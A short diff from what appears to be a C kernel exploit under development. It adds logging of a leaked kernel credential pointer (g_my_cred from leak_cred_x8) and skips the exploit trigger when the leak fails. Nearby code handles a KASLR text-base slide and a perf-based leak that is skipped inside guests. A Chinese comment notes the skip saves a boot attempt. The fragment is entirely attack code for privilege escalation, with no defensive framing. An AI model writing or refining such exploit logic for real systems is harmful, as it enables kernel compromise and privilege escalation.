@@ -4433,7 +4433,13 @@ int main(int argc, char **argv)
     if (g_sock < 0) { perror("socket"); return 1; }
 
     mark("leak-start");
-    if (getenv("G12_LEAK_X8")) { (void)leak_cred_x8(); mark(g_my_cred ? "x8-cred-ok" : "x8-cred-fail"); }
+    if (getenv("G12_LEAK_X8")) {
+        (void)leak_cred_x8();
+        { char _m[96]; snprintf(_m, sizeof _m, "x8-cred %s cred=%llx", g_my_cred ? "ok" : "FAIL",
+            (unsigned long long)g_my_cred); mark(_m); }
+        /* ★A671: 泄漏失败就别触发 —— 否则会用 g_my_cred=0 走错分支，白白浪费一次开机样本 */
+        if (!g_my_cred && getenv("G12_REQUIRE_CRED")) { mark("skip-no-cred"); return 0; }
+    }
     if (getenv("G12_SKIP_SLIDE")) {   /* ★A378: guest 里没有 PMU ⇒ 跳过 perf 泄漏 */
         g_text = getenv("G12_TEXT_BASE") ? (uint64_t)strtoull(getenv("G12_TEXT_BASE"), NULL, 0) : KIMAGE_TEXT_BASE;
         mark("skip-slide");
